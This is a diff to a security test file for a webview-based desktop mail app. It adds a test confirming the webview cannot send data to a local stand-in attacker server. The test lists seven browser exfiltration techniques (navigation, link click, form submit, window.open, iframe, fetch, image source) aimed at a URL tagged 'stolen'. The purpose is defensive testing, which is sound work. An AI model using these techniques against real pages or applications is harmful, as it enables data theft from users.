@@ -7,8 +7,11 @@
 
 import assert from "node:assert/strict";
 import { readFileSync } from "node:fs";
+import { createServer } from "node:http";
+import type { AddressInfo } from "node:net";
 import { join } from "node:path";
 import { after, before, test } from "node:test";
+import { setTimeout as sleep } from "node:timers/promises";
 import { App, Profile, annotate, describe } from "./driver.ts";
 
 const PASSWORD = "correct horse battery staple";
@@ -108,6 +111,37 @@ step("the webview can't use anything it wasn't granted", async () => {
   for (const cmd of ["plugin:dialog|message", "plugin:updater|check", "plugin:event|emit"]) {
     const { error } = await app.invoke(cmd, {});
     assert.match(String(error), /not allowed/, cmd);
+  }
+});
+
+step("the webview can't take data out by leaving the page", async () => {
+  // Stands in for an attacker's server. The CSP doesn't cover navigation.
+  const requests: string[] = [];
+  const server = createServer((req, res) => {
+    requests.push(req.url ?? "");
+    res.end("elsewhere");
+  });
+  await new Promise<void>((done) => server.listen(0, "127.0.0.1", done));
+  try {
+    const url = `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
+    const attempts = {
+      location: "location.href = url",
+      link: "const a = document.createElement('a'); a.href = url; document.body.append(a); a.click(); a.remove()",
+      form: "const f = document.createElement('form'); f.action = url; document.body.append(f); f.submit(); f.remove()",
+      open: "window.open(url)",
+      frame: "const i = document.createElement('iframe'); i.src = url; document.body.append(i); setTimeout(() => i.remove(), 400)",
+      fetch: "fetch(url).catch(() => {})",
+      image: "new Image().src = url",
+    };
+    for (const [name, script] of Object.entries(attempts)) {
+      await app.execute(`const url = arguments[0]; ${script};`, `${url}/${name}?stolen`);
+      await sleep(500);
+      assert.deepEqual(requests, [], name);
+    }
+    await app.see("Example Mail"); // still the app
+  } finally {
+    server.closeAllConnections();
+    server.close();
   }
 });
 
